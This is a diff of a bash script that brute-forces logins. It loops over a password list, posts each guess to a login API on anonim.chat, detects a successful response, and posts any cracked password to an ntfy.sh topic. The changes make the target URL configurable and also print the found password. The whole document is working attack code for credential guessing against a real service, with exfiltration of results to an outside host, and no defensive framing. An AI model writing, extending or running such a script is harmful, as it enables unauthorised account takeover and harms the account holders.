@@ -1,5 +1,5 @@
 #!/bin/bash
-API="https://anonim.chat/api/1.2/users/login?cookie"
+API="${API:-https://anonim.chat/api/1.2/users/login?cookie}"
 TOPIC="${TOPIC:-alaa-all1a-9f3k2}"
 norm() { printf '%s' "$1" | tr -d ' \n\r\t'; }
 is_hit() { case "$(norm "$1")" in *'"success":true'*) return 0 ;; *) return 1 ;; esac; }
@@ -20,6 +20,7 @@ while IFS= read -r pw; do
     if mkdir found.lock 2>/dev/null; then
       printf '%s' "$pw" > found.flag
       curl -s -d "FOUND: $pw" "https://ntfy.sh/$TOPIC" >/dev/null
+      echo "FOUND: $pw"
     fi
   fi
   sleep 0.03
